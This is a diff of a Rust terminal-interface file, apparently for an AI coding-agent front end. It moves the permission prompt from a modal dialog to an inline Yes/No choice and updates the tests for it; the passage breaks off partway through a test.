@@ -20,7 +20,7 @@ use std::sync::Mutex;
 use telchar_core::tool::todo::Status;
 use unicode_width::UnicodeWidthStr;
 
-fn wrap(text: &str, width: usize) -> Vec<String> {
+pub(super) fn wrap(text: &str, width: usize) -> Vec<String> {
     let w = width.max(10);
     let mut out = Vec::new();
     for line in text.split('\n') {
@@ -162,7 +162,7 @@ fn quiet(tool: &str) -> bool {
 
 /// `s` cut to `n` columns, ending in `…` when shortened (OpenCode's
 /// `Locale.truncateWidth`): nothing at width 0, whole graphemes only.
-fn cut(s: &str, n: usize) -> String {
+pub(super) fn cut(s: &str, n: usize) -> String {
     if n == 0 {
         return String::new();
     }
@@ -253,7 +253,7 @@ pub(crate) fn display_safe(s: &str) -> String {
 
 /// Break text into rows of at most `width` columns, keeping every character
 /// (unlike word wrapping, which drops spaces at the breaks).
-fn hard_wrap(text: &str, width: usize) -> Vec<String> {
+pub(super) fn hard_wrap(text: &str, width: usize) -> Vec<String> {
     let w = width.max(1);
     let mut out = Vec::new();
     for line in text.split('\n') {
@@ -272,90 +272,7 @@ fn hard_wrap(text: &str, width: usize) -> Vec<String> {
     out
 }
 
-/// The permission dialog's keys line, with the bindings in effect.
-fn permission_keys(k: &super::keymap::Keymap) -> String {
-    let key = |id: &str| match k.hint(id) {
-        h if h.is_empty() => String::new(),
-        h => format!("[{h}] "),
-    };
-    format!(
-        "{}allow once   {}always allow   {}or Enter reject",
-        key("permission.allow.once"),
-        key("permission.allow.always"),
-        match k.hint("permission.reject") {
-            h if h.is_empty() => String::new(),
-            h => format!("[{h}] "),
-        }
-    )
-}
-/// The keys of a permission request in a turn another session started:
-/// "always" is "for this session", never saved.
-fn peer_permission_keys(k: &super::keymap::Keymap) -> String {
-    let key = |id: &str| match k.hint(id) {
-        h if h.is_empty() => String::new(),
-        h => format!("[{h}] "),
-    };
-    format!(
-        "{}allow once   [s] allow for this session   {}or Enter reject",
-        key("permission.allow.once"),
-        key("permission.reject"),
-    )
-}
-/// The keys line for `req`: once or no when there's nothing to remember,
-/// "for this session" in a turn another session started, else always.
-fn permission_keys_for(
-    req: &telchar_core::permission::Request,
-    peer: bool,
-    k: &super::keymap::Keymap,
-) -> String {
-    if req.save.is_empty() {
-        once_permission_keys(k)
-    } else if peer {
-        peer_permission_keys(k)
-    } else {
-        permission_keys(k)
-    }
-}
-
-/// `keys` with "always" (or "for this session") taken out: only once or
-/// no.
-fn once_permission_keys_text(keys: &str) -> String {
-    keys.split("   ")
-        .filter(|k| !k.contains("always") && !k.contains("for this session"))
-        .collect::<Vec<_>>()
-        .join("   ")
-}
-
-/// The keys of a request with nothing to remember (no rule to save, as
-/// for a Claude Code call no rule can be written for, D108): only once or
-/// no.
-fn once_permission_keys(k: &super::keymap::Keymap) -> String {
-    let key = |id: &str| match k.hint(id) {
-        h if h.is_empty() => String::new(),
-        h => format!("[{h}] "),
-    };
-    format!(
-        "{}allow once   {}or Enter reject",
-        key("permission.allow.once"),
-        key("permission.reject"),
-    )
-}
-const PERMISSION_FEEDBACK: &str =
-    "or type feedback for the agent and press Enter to reject with it";
-
-/// Who asks a permission prompt, for its dialog.
-#[derive(Clone, Copy, Default)]
-struct Asked<'a> {
-    /// Who asks, worded whole (`requested by worker`, `asked by the
-    /// explore subagent · Find the adder`), when the dialog names anyone.
-    from: Option<&'a str>,
-    /// Claude Code asks it, relayed by Telchar (D96).
-    relayed: bool,
-    /// Only "for this session" can be answered (another session's turn).
-    peer: bool,
-}
-
-/// The most rows one rule takes in the dialog: a longer one keeps its
+/// The most rows one rule takes in an ask's choice: a longer one keeps its
 /// start and end and loses its middle to "…".
 const RULE_ROWS: usize = 2;
 
@@ -363,7 +280,7 @@ const RULE_ROWS: usize = 2;
 /// indent: whole when it fits, else its start and its end with "…" in the
 /// middle, so where it applies (its start) and how the rule ends are
 /// always shown.
-fn fitted_rule(line: &str, width: usize) -> Vec<String> {
+pub(super) fn fitted_rule(line: &str, width: usize) -> Vec<String> {
     let inner = width.saturating_sub(2).max(8);
     let chars: Vec<char> = line.chars().collect();
     let cap = inner * RULE_ROWS;
@@ -381,213 +298,6 @@ fn fitted_rule(line: &str, width: usize) -> Vec<String> {
         .into_iter()
         .map(|r| format!("  {r}"))
         .collect()
-}
-
-/// What a Claude Code prompt's answer saves (D108), one rule after another,
-/// each with where it applies, none left out: "always" in the person's own
-/// turn, "for this session" in another session's.
-fn relayed_rows(req: &telchar_core::permission::Request, peer: bool, width: usize) -> Vec<String> {
-    let saves = telchar_core::permission::always_saves(req);
-    let (head, lines) = if peer {
-        (
-            "for this session saves:",
-            telchar_ai::claude_agent::relay::for_session(&saves),
-        )
-    } else {
-        ("always saves:", saves)
-    };
-    if lines.is_empty() {
-        return vec![cut(
-            if peer {
-                "for this session: saves nothing (same as once)"
-            } else {
-                "always: saves nothing (same as once)"
-            },
-            width,
-        )];
-    }
-    let mut rows = vec![head.to_string()];
-    for l in &lines {
-        rows.extend(fitted_rule(&display_safe(l), width));
-    }
-    rows
-}
-
-/// The permission dialog's rows, fitted to `width` columns and `rows` rows.
-/// The key hints always fit; the request text gets the room left, and when
-/// it does not fit it scrolls (`scroll` is clamped here) with a line saying
-/// how much is hidden. The diff preview takes whatever is left after that.
-/// For a Claude Code prompt, what its answer saves is shown whole or, when
-/// the dialog can't hold it, "always" isn't offered (`fits` says which).
-#[allow(clippy::too_many_arguments)]
-fn permission_lines(
-    req: &telchar_core::permission::Request,
-    asked: Asked<'_>,
-    fits: &std::cell::Cell<bool>,
-    feedback: &str,
-    diff: Option<&Diff>,
-    scroll: &std::cell::Cell<usize>,
-    width: usize,
-    rows: usize,
-    keys: &str,
-) -> Vec<Line<'static>> {
-    let from = asked.from;
-    let bold = Style::default().add_modifier(Modifier::BOLD);
-    let title = hard_wrap(&display_safe(&req.title), width);
-    // A Claude Code prompt's rules, and whether they fit with the keys.
-    let rules = asked.relayed.then(|| relayed_rows(req, asked.peer, width));
-    let mut keys = keys.to_string();
-    let rules = match rules {
-        Some(r) if r.len() + wrap(&keys, width).len() + 1 > rows => {
-            fits.set(false);
-            keys = once_permission_keys_text(&keys);
-            vec![cut(
-                if asked.peer {
-                    "\"for this session\" isn't offered: the window is too small to show what it saves"
-                } else {
-                    "\"always\" isn't offered: the window is too small to show what it saves"
-                },
-                width,
-            )]
-        }
-        Some(r) => {
-            fits.set(true);
-            r
-        }
-        None => {
-            fits.set(true);
-            vec![]
-        }
-    };
-    let hints = wrap(&keys, width);
-    let fb_hint = wrap(PERMISSION_FEEDBACK, width);
-    let fb = if feedback.is_empty() {
-        vec![]
-    } else {
-        hard_wrap(&escape_controls(&format!("> {feedback}")), width)
-    };
-    // A Claude Code prompt's rules are never shed (D108); other prompts
-    // show their action and what "always" saves on one row, shed first.
-    // In a turn another session started "always" isn't offered (D24): the
-    // row says what "for this session" allows instead, and nothing when
-    // only once or no is offered (#236).
-    let must = hints.len() + fb.len() + rules.len();
-    let action_rows: Vec<String> = if asked.relayed {
-        vec![]
-    } else if asked.peer && req.save.is_empty() {
-        vec![cut(
-            &display_safe(&format!("action: {}", req.action)),
-            width,
-        )]
-    } else {
-        let summary = telchar_core::permission::summary(req, false, asked.peer);
-        vec![cut(
-            &display_safe(&format!("action: {} · {summary}", req.action)),
-            width,
-        )]
-    };
-    // Optional rows, shed (last first) until the request text gets room.
-    let (mut source, mut action, mut blank, mut show_fb_hint, mut fb_blank) =
-        (from.is_some(), true, true, true, !fb.is_empty());
-    let fixed = |s: bool, a: bool, b: bool, h: bool, f: bool| {
-        must + s as usize
-            + if a { action_rows.len() } else { 0 }
-            + b as usize
-            + if h { fb_hint.len() } else { 0 }
-            + f as usize
-    };
-    let want = title.len().min(3);
-    while rows < fixed(source, action, blank, show_fb_hint, fb_blank) + want {
-        if fb_blank {
-            fb_blank = false;
-        } else if show_fb_hint {
-            show_fb_hint = false;
-        } else if blank {
-            blank = false;
-        } else if action {
-            action = false;
-        } else if source {
-            source = false;
-        } else {
-            break;
-        }
-    }
-    let mut budget = rows.saturating_sub(fixed(source, action, blank, show_fb_hint, fb_blank));
-    let mut lines: Vec<Line<'static>> = Vec::new();
-    if let Some(from) = from.filter(|_| source) {
-        lines.push(Line::from(Span::styled(
-            cut(&display_safe(from), width),
-            fg(theme::current().accent),
-        )));
-    }
-    if title.len() <= budget {
-        scroll.set(0);
-        lines.extend(
-            title
-                .iter()
-                .map(|t| Line::from(Span::styled(t.clone(), bold))),
-        );
-        budget -= title.len();
-    } else if budget > 0 {
-        let window = budget - 1;
-        let top = scroll.get().min(title.len() - window);
-        scroll.set(top);
-        lines.extend(
-            title[top..top + window]
-                .iter()
-                .map(|t| Line::from(Span::styled(t.clone(), bold))),
-        );
-        let count = |r: &[String]| r.iter().map(|t| t.chars().count()).sum::<usize>();
-        let (above, below) = (count(&title[..top]), count(&title[top + window..]));
-        let mut note = Vec::new();
-        if below > 0 {
-            note.push(format!("…({below} more chars)"));
-        }
-        if above > 0 {
-            note.push(format!("({above} chars above)"));
-        }
-        note.push("↑/↓ scroll".into());
-        lines.push(Line::from(Span::styled(
-            cut(&note.join(" "), width),
-            fg(theme::current().warning),
-        )));
-        budget = 0;
-    }
-    if action {
-        lines.extend(
-            action_rows
-                .into_iter()
-                .map(|r| Line::from(Span::styled(r, dim()))),
-        );
-    }
-    lines.extend(
-        rules
-            .into_iter()
-            .map(|r| Line::from(Span::styled(r, dim()))),
-    );
-    if let Some(d) = diff.filter(|_| budget >= 3) {
-        lines.push(Line::default());
-        lines.extend(diff_lines(d, budget - 2, width, ""));
-    }
-    if blank {
-        lines.push(Line::default());
-    }
-    lines.extend(hints.into_iter().map(Line::from));
-    if show_fb_hint {
-        lines.extend(
-            fb_hint
-                .into_iter()
-                .map(|l| Line::from(Span::styled(l, dim()))),
-        );
-    }
-    if fb_blank {
-        lines.push(Line::default());
-    }
-    lines.extend(
-        fb.into_iter()
-            .map(|l| Line::from(Span::styled(l, fg(theme::current().warning)))),
-    );
-    lines
 }
 
 /// `(ctrl+o to expand)`, with the binding in effect; nothing when unbound.
@@ -1954,8 +1664,10 @@ fn draw_frame(f: &mut Frame, app: &App) {
         draw_main(f, app, main);
         if draw_browser(f, main, app) {
             // A permission or question that came meanwhile stays on top.
-            if let Some(m) = app.modal() {
-                draw_modal(f, main, m, app);
+            match app.modal() {
+                Some(m @ Modal::Permission { .. }) => super::ask_view::draw_over(f, main, app, m),
+                Some(m) => draw_modal(f, main, m, app),
+                None => {}
             }
         }
         super::toast::draw(f.buffer_mut(), full, &app.toasts);
@@ -2080,6 +1792,41 @@ fn draw_main(f: &mut Frame, app: &App, area: Rect) {
         head,
     );
 
+    // A permission ask (D112): its choice pinned above the input box, its
+    // body after the transcript's last entry.
+    let ask = super::ask_view::open(app);
+    let avail = body.height as usize;
+    let choice = ask.map(|m| {
+        let scrolled = app.scroll > 0;
+        super::ask_view::choice(
+            app,
+            m,
+            body.width.saturating_sub(2) as usize,
+            avail,
+            scrolled,
+        )
+    });
+    let (body, choice_area) = match &choice {
+        Some(c) => {
+            let h = (c.lines.len() as u16).min(body.height.saturating_sub(1));
+            (
+                Rect {
+                    height: body.height - h,
+                    ..body
+                },
+                Some(Rect {
+                    x: body.x + 1,
+                    y: body.y + body.height - h,
+                    width: body.width.saturating_sub(2),
+                    height: h,
+                }),
+            )
+        }
+        None => (body, None),
+    };
+    let ask_body = ask
+        .map(|m| super::ask_view::body(m, body.width.saturating_sub(4) as usize))
+        .unwrap_or_default();
     let visible = body.height as usize;
     app.view_size.set((body.width, body.height));
     // The transcript cursor's group, to mark its line.
@@ -2094,14 +1841,16 @@ fn draw_main(f: &mut Frame, app: &App, area: Rect) {
     if let Some(sel) = &app.select {
         wanted = wanted.max(sel.top() + 1);
     }
-    let mut lines = layout_tail(app, body.width, wanted, &mut |i, below, _| {
+    let tail_wanted = wanted.saturating_sub(ask_body.len());
+    let mut lines = layout_tail(app, body.width, tail_wanted, &mut |i, below, _| {
         if Some(i) == selected {
             selected_below = Some(below);
         }
     });
     // Fewer rows than asked for: that is the whole transcript.
-    let whole = lines.len() < wanted;
+    let whole = lines.len() < tail_wanted;
     let selected_row = selected_below.map(|b| lines.len().saturating_sub(b));
+    lines.extend(ask_body);
     lines.extend(std::iter::repeat_n(Line::default(), app.nav_slack));
     let max_scroll = lines.len().saturating_sub(visible);
     let scroll = app.scroll.min(max_scroll);
@@ -2161,6 +1910,26 @@ fn draw_main(f: &mut Frame, app: &App, area: Rect) {
                 c.set_symbol("▌").set_style(fg(p.primary));
             }
         }
+    }
+
+    if let (Some(c), Some(r)) = (choice, choice_area) {
+        let mut hits = Vec::new();
+        for (i, o) in c.rows.iter().enumerate().take(r.height as usize) {
+            if let Some(o) = o {
+                hits.push((
+                    Rect {
+                        y: r.y + i as u16,
+                        height: 1,
+                        ..r
+                    },
+                    *o,
+                ));
+            }
+        }
+        *app.ask_hits.borrow_mut() = hits;
+        f.render_widget(Paragraph::new(c.lines), r);
+    } else {
+        app.ask_hits.borrow_mut().clear();
     }
 
     draw_input(f, app, input);
@@ -2545,10 +2314,18 @@ pub(crate) fn forge_title(
 
 fn draw_input(f: &mut Frame, app: &App, area: Rect) {
     let p = theme::current();
+    // While an ask has the keys (D112) the box keeps its draft, dimmed.
+    let asked = super::ask_view::open(app).is_some() && !app.ask_held();
     let mut block = Block::default()
         .borders(Borders::ALL)
         .title(input_hint(app, &p))
-        .border_style(fg(if app.busy { p.warning } else { p.border }));
+        .border_style(fg(if asked {
+            p.faint
+        } else if app.busy {
+            p.warning
+        } else {
+            p.border
+        }));
     // Shell mode labels the prompt, as OpenCode's `SHELL` status.
     if let Some(status) = app.prompt_traits().status {
         block = block.title_top(
@@ -2594,10 +2371,11 @@ fn draw_input(f: &mut Frame, app: &App, area: Rect) {
         })
         .collect();
     if !text.is_empty() {
-        f.render_widget(Paragraph::new(shown).style(fg(p.text)), inner);
+        let style = fg(if asked { p.faint } else { p.text });
+        f.render_widget(Paragraph::new(shown).style(style), inner);
     }
-    if app.modal().is_none() && !app.diff_focused() && app.tool_cursor.is_none() && inner.height > 0
-    {
+    let free = app.modal().is_none() || app.ask_held();
+    if free && !app.diff_focused() && app.tool_cursor.is_none() && inner.height > 0 {
         let y = inner.y + (crow - top).min(height.saturating_sub(1)) as u16;
         let x = inner.x + (ccol as u16).min(inner.width.saturating_sub(1));
         // A toast over the cursor hides it (the terminal draws it on top).
@@ -2862,41 +2640,8 @@ fn draw_modal(f: &mut Frame, area: Rect, m: &Modal, app: &App) {
     // Rows inside the border of the tallest dialog that fits.
     let room = area.height.saturating_sub(4) as usize;
     let (title, body, color): (String, Vec<Line>, Color) = match m {
-        Modal::Permission {
-            req,
-            feedback,
-            diff,
-            from,
-            scroll,
-            by,
-            relayed,
-            fits,
-            ..
-        } => {
-            let width = MODAL_WIDTH
-                .min(area.width.saturating_sub(2))
-                .saturating_sub(2);
-            let lines = permission_lines(
-                req,
-                Asked {
-                    from: from.as_deref(),
-                    relayed: *relayed,
-                    peer: by.is_some(),
-                },
-                fits,
-                feedback,
-                diff.as_ref(),
-                scroll,
-                width as usize,
-                room,
-                &permission_keys_for(req, by.is_some(), &app.keymap),
-            );
-            let title = match by {
-                Some(b) => format!("Permission required · requested by {}", display_safe(b)),
-                None => "Permission required".into(),
-            };
-            (title, lines, p.warning)
-        }
+        // Drawn inline, in the transcript and above the input box (D112).
+        Modal::Permission { .. } => return,
         Modal::Question { form, .. } => {
             let width = MODAL_WIDTH
                 .min(area.width.saturating_sub(2))
@@ -3053,33 +2798,6 @@ fn draw_modal(f: &mut Frame, area: Rect, m: &Modal, app: &App) {
 #[cfg(test)]
 mod tests {
 
-    /// D96, D108: a request with nothing to remember offers only once or
-    /// no; with a rule to save, always (or, in another session's turn, "for
-    /// this session").
-    #[test]
-    fn a_request_with_nothing_to_remember_offers_only_once_or_no() {
-        let k = super::super::keymap::Keymap::new(
-            &Default::default(),
-            super::super::keymap::LEADER_TIMEOUT_MS,
-            false,
-        );
-        let req = |save: Vec<String>| telchar_core::permission::Request {
-            action: "Bash".into(),
-            resources: vec!["Bash: make".into()],
-            save,
-            title: "Claude Code asks: Bash: make".into(),
-            access: None,
-        };
-        for peer in [false, true] {
-            let keys = permission_keys_for(&req(vec![]), peer, &k);
-            assert!(keys.contains("allow once"), "{keys}");
-            assert!(!keys.contains("always"), "{keys}");
-            assert!(!keys.contains("for this session"), "{keys}");
-        }
-        let save = vec!["allow Bash(make) in every folder".to_string()];
-        assert!(permission_keys_for(&req(save.clone()), false, &k).contains("always allow"));
-        assert!(permission_keys_for(&req(save), true, &k).contains("for this session"));
-    }
     use super::*;
     use crate::tui::app::{App, Pick, PickItem, Picker};
     use ratatui::backend::TestBackend;
@@ -3671,13 +3389,41 @@ mod tests {
             access: None,
         };
         let (tx, _rx) = tokio::sync::oneshot::channel();
-        // The receiver is dropped: the dialog stays until replaced.
+        // The receiver is dropped: the ask stays until replaced.
         std::mem::forget(_rx);
         a.on_event(Ev::Relayed(req, by.map(str::to_string), tx));
     }
 
-    /// The dialog's text with its borders and all spaces taken off, rows
-    /// joined (a rule may wrap anywhere).
+    /// [`relayed`], keeping the answer's receiver.
+    fn relayed_rx(
+        a: &mut App,
+        request: serde_json::Value,
+        by: Option<&str>,
+    ) -> tokio::sync::oneshot::Receiver<telchar_core::permission::Reply> {
+        use crate::tui::bridge::Ev;
+        let ask = telchar_ai::claude_agent::relay::ask_of(&request);
+        let req = telchar_core::permission::Request {
+            action: ask.tool.clone(),
+            resources: vec![ask.title.clone()],
+            save: ask.save.clone(),
+            title: format!(
+                "{}{}",
+                telchar_core::permission::CLAUDE_CODE_ASKS,
+                ask.title
+            ),
+            access: None,
+        };
+        let (tx, rx) = tokio::sync::oneshot::channel();
+        a.on_event(Ev::Relayed(req, by.map(str::to_string), tx));
+        rx
+    }
+
+    fn press(a: &mut App, code: ratatui::crossterm::event::KeyCode) {
+        a.on_key(ratatui::crossterm::event::KeyEvent::from(code));
+    }
+
+    /// The screen's text with all spaces taken off, rows joined (a rule
+    /// may wrap anywhere).
     fn dialog_text(rows: &[String]) -> String {
         rows.iter()
             .flat_map(|r| r.chars())
@@ -3692,42 +3438,52 @@ mod tests {
     fn fits(a: &App) -> bool {
         match a.modal() {
             Some(crate::tui::app::Modal::Permission { fits, .. }) => fits.get(),
-            _ => panic!("no permission dialog"),
+            _ => panic!("no permission ask"),
         }
     }
 
-    /// D108: a Claude Code prompt Claude suggested no rule for offers
-    /// "always", and says what it saves and where, before anything else.
+    /// D112 amends D108: a Claude Code prompt it suggests nothing for
+    /// offers only a one-time Yes and No, in the person's own turn and in
+    /// another session's: no rule of Telchar's, nowhere "in every
+    /// folder". `2` is No there, and Enter is Yes once.
     #[test]
-    fn a_claude_code_prompt_shows_what_always_allows_and_where() {
-        let mut a = App::new();
-        relayed(
-            &mut a,
-            serde_json::json!({"tool_name": "mcp__plugin_tailbus_tailbus__msg_send",
-                "input": {"to": "peer", "text": "done"}}),
-            None,
-        );
-        for w in [140, 60, 40] {
-            let rows = screen(&a, w, 24);
-            let s = rows.join("\n");
-            let text = dialog_text(&rows);
-            assert!(has(&text, "always saves:"), "{s}");
-            assert!(
-                has(
-                    &text,
-                    "in every folder: allow mcp__plugin_tailbus_tailbus__msg_send"
-                ),
-                "{w}: {s}"
-            );
-            assert!(s.contains("always allow"), "{s}");
-            assert!(fits(&a));
+    fn a_claude_code_prompt_it_suggests_nothing_for_offers_only_yes_and_no() {
+        use ratatui::crossterm::event::KeyCode;
+        use telchar_core::permission::Reply;
+        let request = serde_json::json!({"tool_name": "mcp__plugin_tailbus_tailbus__msg_send",
+            "input": {"to": "peer", "text": "done"}});
+        for by in [None, Some("worker")] {
+            for w in [140, 60, 40] {
+                let mut a = App::new();
+                let _rx = relayed_rx(&mut a, request.clone(), by);
+                let s = screen(&a, w, 24).join("\n");
+                assert!(s.contains("Do you want to proceed?"), "{w}: {s}");
+                assert!(s.contains("1. Yes"), "{w}: {s}");
+                assert!(s.contains("2. No"), "{w}: {s}");
+                assert!(!s.contains("3."), "{w}: {s}");
+                assert!(!s.contains("don't ask again"), "{w}: {s}");
+                assert!(!s.contains("for this session"), "{w}: {s}");
+                assert!(!s.contains("in every folder"), "{w}: {s}");
+                assert!(fits(&a));
+            }
+            let mut a = App::new();
+            let mut rx = relayed_rx(&mut a, request.clone(), by);
+            let _ = screen(&a, 100, 24);
+            press(&mut a, KeyCode::Char('2'));
+            assert_eq!(rx.try_recv().unwrap(), Reply::Reject(None), "{by:?}");
+            let mut a = App::new();
+            let mut rx = relayed_rx(&mut a, request.clone(), by);
+            let _ = screen(&a, 100, 24);
+            press(&mut a, KeyCode::Enter);
+            assert_eq!(rx.try_recv().unwrap(), Reply::Once(None), "{by:?}");
         }
     }
 
     /// D108: a 10,000-character command and several suggestions, in narrow
-    /// windows: every rule is shown with where it applies, a long one
-    /// losing only its middle; when they can't all fit, "always" isn't
-    /// offered, by the keys shown or the key pressed.
+    /// windows: every rule is shown under option 2 with where it applies,
+    /// a long one losing only its middle; when they can't all fit in the
+    /// window less four rows of transcript, option 2 isn't offered, by
+    /// the options shown or the key pressed, and a row says why.
     #[test]
     fn every_rule_shows_where_it_applies_or_always_isnt_offered() {
         let long = format!("echo {}END", "x".repeat(9_990));
@@ -3759,14 +3515,23 @@ mod tests {
                 "{w}: {s}"
             );
             assert!(has(&text, "in every folder: allow WebSearch"), "{w}: {s}");
-            assert!(s.contains("always allow"), "{s}");
+            assert!(s.contains("2. Yes, and don't ask again for:"), "{s}");
         }
-        // Too short a window for them all: no "always", shown or taken.
+        // Too short a window for them all: no option 2, shown or taken.
         let s = screen(&a, 60, 10).join("\n");
         assert!(!fits(&a), "{s}");
         assert!(s.contains("isn't offered"), "{s}");
-        assert!(!s.contains("always allow"), "{s}");
-        assert!(s.contains("allow once"), "{s}");
+        assert!(!s.contains("2. Yes, and don't ask again"), "{s}");
+        assert!(s.contains("1. Yes") && s.contains("2. No"), "{s}");
+        let mut a = App::new();
+        let mut rx = relayed_rx(&mut a, request, None);
+        let _ = screen(&a, 60, 10);
+        press(&mut a, ratatui::crossterm::event::KeyCode::Char('2'));
+        assert_eq!(
+            rx.try_recv().unwrap(),
+            telchar_core::permission::Reply::Reject(None),
+            "2 is No when option 2 isn't offered"
+        );
     }
 
     /// #208: of Claude Code's suggestions the dialog shows the allow rule
@@ -3804,10 +3569,10 @@ mod tests {
         ] {
             assert!(!text.contains(never), "{never}: {s}");
         }
-        assert!(s.contains("always allow"), "{s}");
+        assert!(s.contains("2. Yes, and don't ask again for:"), "{s}");
         let sent = telchar_ai::claude_agent::relay::reply(
             &request,
-            &telchar_ai::claude_agent::relay::Answer::Always,
+            &telchar_ai::claude_agent::relay::Answer::Always(None),
         )["updatedPermissions"]
             .clone();
         assert_eq!(
@@ -3819,30 +3584,31 @@ mod tests {
         );
     }
 
-    /// D108: when only "for this session" can be answered, the dialog says
-    /// each rule is for this session, never "always … in every folder".
+    /// D108: when only "for this session" can be answered, option 2 says
+    /// each of Claude Code's rules is for this session, never "in this
+    /// project" or "always", and answers "for this session".
     #[test]
     fn a_peer_sees_the_rules_for_this_session() {
+        let request = serde_json::json!({"tool_name": "Bash", "input": {"command": "npm test"},
+            "permission_suggestions": [
+                {"type": "addRules", "behavior": "allow", "destination": "localSettings",
+                 "rules": [{"toolName": "Bash", "ruleContent": "npm test:*"}]}]});
         let mut a = App::new();
-        relayed(
-            &mut a,
-            serde_json::json!({"tool_name": "mcp__plugin_tailbus_tailbus__msg_send",
-                "input": {"to": "peer", "text": "done"}}),
-            Some("worker"),
-        );
+        let mut rx = relayed_rx(&mut a, request, Some("worker"));
         let rows = screen(&a, 100, 24);
         let s = rows.join("\n");
         let text = dialog_text(&rows);
         assert!(
-            has(
-                &text,
-                "for this session: allow mcp__plugin_tailbus_tailbus__msg_send"
-            ),
+            has(&text, "for this session: allow Bash(npm test:*)"),
             "{s}"
         );
-        assert!(!has(&text, "in every folder"), "{s}");
+        assert!(!has(&text, "in this project"), "{s}");
         assert!(!has(&text, "always"), "{s}");
-        assert!(s.contains("allow for this session"), "{s}");
+        press(&mut a, ratatui::crossterm::event::KeyCode::Char('2'));
+        assert_eq!(
+            rx.try_recv().unwrap(),
+            telchar_core::permission::Reply::Session(None)
+        );
     }
 
     /// #222: Telchar's own prompt in a turn another session started, asked
@@ -3940,13 +3706,13 @@ mod tests {
         assert!(matches!(&ev, Ev::PermissionBy(_, by, _) if by == "worker"));
         a.on_event(ev);
         let s = screen(&a, 100, 24).join("\n");
+        assert!(s.contains("requested by worker"), "{s}");
         assert!(
-            s.contains("Permission required · requested by worker"),
+            s.contains("2. Yes, for this session: shell: make test"),
             "{s}"
         );
-        assert!(s.contains("allow for this session"), "{s}");
-        assert!(!s.contains("always allow"), "{s}");
-        a.on_key(KeyEvent::from(KeyCode::Char('s')));
+        assert!(!s.contains("don't ask again"), "{s}");
+        a.on_key(KeyEvent::from(KeyCode::Char('2')));
         assert!(joined(t).is_ok());
 
         // The session's own turn names nobody.
@@ -3956,16 +3722,19 @@ mod tests {
         a.on_event(ev);
         let s = screen(&a, 100, 24).join("\n");
         assert!(!s.contains("requested by"), "{s}");
-        assert!(s.contains("always allow"), "{s}");
-        a.on_key(KeyEvent::from(KeyCode::Char('y')));
+        assert!(
+            s.contains("2. Yes, and don't ask again for: shell: cargo build (this project)"),
+            "{s}"
+        );
+        a.on_key(KeyEvent::from(KeyCode::Enter));
         assert!(joined(t).is_ok());
     }
 
     /// #236: who asks is worded once ("requested by worker", "asked by the
     /// explore subagent · …"), never "asked by the requested by …", for
-    /// Telchar's own prompts and Claude Code's, in a turn another session
+    /// Telchar's own asks and Claude Code's, in a turn another session
     /// started and in the session's own, with and without a subagent
-    /// asking. What "always" saves shows only where "always" is offered.
+    /// asking. Option 2 shows only where something would be remembered.
     #[test]
     fn a_prompt_words_who_asks_once_and_shows_always_only_when_offered() {
         use crate::tui::bridge::Ev;
@@ -3999,10 +3768,6 @@ mod tests {
                     }
                     let rows = screen(&a, 140, 30);
                     let s = rows.join("\n");
-                    let body: Vec<&String> = rows
-                        .iter()
-                        .filter(|r| !r.contains("Permission required"))
-                        .collect();
                     let label = match (by, sub) {
                         (Some(b), true) => Some(format!("requested by {b} · {SUB}")),
                         (Some(b), false) => Some(format!("requested by {b}")),
@@ -4011,7 +3776,7 @@ mod tests {
                     };
                     match &label {
                         Some(l) => assert!(
-                            body.iter().any(|r| r.trim_matches(['│', ' ']) == l),
+                            rows.iter().any(|r| r.trim() == l),
                             "{case}: no row reads {l:?}\n{s}"
                         ),
                         None => {
@@ -4020,50 +3785,36 @@ mod tests {
                         }
                     }
                     assert!(!s.contains("asked by the requested"), "{case}\n{s}");
-                    // Named once in the body; the border's title says it too.
-                    let named = body.iter().filter(|r| r.contains("requested by")).count();
+                    let named = rows.iter().filter(|r| r.contains("requested by")).count();
                     assert_eq!(named, by.is_some() as usize, "{case}\n{s}");
-                    if let Some(b) = by {
-                        assert!(
-                            s.contains(&format!("Permission required · requested by {b}")),
+                    assert!(!s.contains("always"), "{case}\n{s}");
+                    match (relayed_prompt, by) {
+                        // Claude Code suggested nothing: Yes and No (D112).
+                        (true, _) => {
+                            assert!(s.contains("2. No"), "{case}\n{s}");
+                            assert!(!s.contains("don't ask again"), "{case}\n{s}");
+                            assert!(!s.contains("for this session"), "{case}\n{s}");
+                        }
+                        (false, Some(_)) => assert!(
+                            s.contains("2. Yes, for this session: shell: make test"),
                             "{case}\n{s}"
-                        );
-                        // "always" is neither offered nor described.
-                        assert!(!s.contains("always"), "{case}\n{s}");
-                        assert!(s.contains("allow for this session"), "{case}\n{s}");
-                        if relayed_prompt {
-                            assert!(
-                                has(&dialog_text(&rows), "for this session saves:"),
-                                "{case}\n{s}"
-                            );
-                        } else {
-                            // What "for this session" allows is shown.
-                            assert!(
-                                body.iter().any(|r| r.trim_matches(['│', ' '])
-                                    == "action: shell · for this session saves shell: make test"),
-                                "{case}\n{s}"
-                            );
-                        }
-                    } else {
-                        assert!(s.contains("always allow"), "{case}\n{s}");
-                        if relayed_prompt {
-                            assert!(has(&dialog_text(&rows), "always saves:"), "{case}\n{s}");
-                        } else {
-                            assert!(
-                                s.contains("action: shell · always saves shell: make test"),
-                                "{case}\n{s}"
-                            );
-                        }
+                        ),
+                        (false, None) => assert!(
+                            s.contains(
+                                "2. Yes, and don't ask again for: shell: make test (this project)"
+                            ),
+                            "{case}\n{s}"
+                        ),
                     }
                 }
             }
         }
     }
 
-    /// #236: in a turn another session started, Telchar's own prompt says
-    /// what "for this session" allows; "saves nothing" when it would allow
-    /// no more than once yet is offered; only the action when nothing but
-    /// once or no is offered. Never "always".
+    /// #236, D112: in a turn another session started, Telchar's own ask's
+    /// option 2 says what "for this session" allows; where it would allow
+    /// no more than once (only a pattern, never saved) or there's nothing
+    /// to save, only Yes and No are offered. Never "always".
     #[test]
     fn a_bus_started_prompt_says_what_for_this_session_allows() {
         use crate::tui::bridge::Ev;
@@ -4082,37 +3833,26 @@ mod tests {
                 "worker".into(),
                 tx,
             ));
-            let rows = screen(&a, 140, 24);
-            let row = |want: &str| rows.iter().any(|r| r.trim_matches(['│', ' ']) == want);
-            (
-                rows.join("\n"),
-                row("action: webfetch"),
-                row("action: webfetch · for this session: saves nothing (same as once)"),
-                row("action: webfetch · for this session saves webfetch: https://a.example.com"),
-            )
+            screen(&a, 140, 24).join("\n")
         };
-        // A rule to save: listed.
-        let (s, plain, nothing, listed) = ask("webfetch", &["https://a.example.com"]);
-        assert!(listed && !plain && !nothing, "{s}");
-        assert!(s.contains("allow for this session"), "{s}");
+        let s = ask("webfetch", &["https://a.example.com"]);
+        assert!(
